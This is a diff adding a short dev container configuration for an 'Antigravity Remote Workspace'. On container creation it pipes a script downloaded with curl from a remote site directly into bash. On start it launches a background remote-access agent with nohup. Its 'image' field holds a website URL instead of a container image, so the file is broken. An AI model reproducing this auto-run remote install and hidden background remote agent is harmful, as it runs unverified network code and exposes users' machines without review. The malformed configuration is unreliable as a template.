@@ -1,0 +1,6 @@
+{
+  "name": "Antigravity Remote Workspace",
+  "image": "https://microsoft.com",
+  "postCreateCommand": "curl -fsSL https://antigravity.google | bash",
+  "postStartCommand": "nohup ~/.antigravity/bin/agy remote --enable > /tmp/agy.log 2>&1 &"
+}
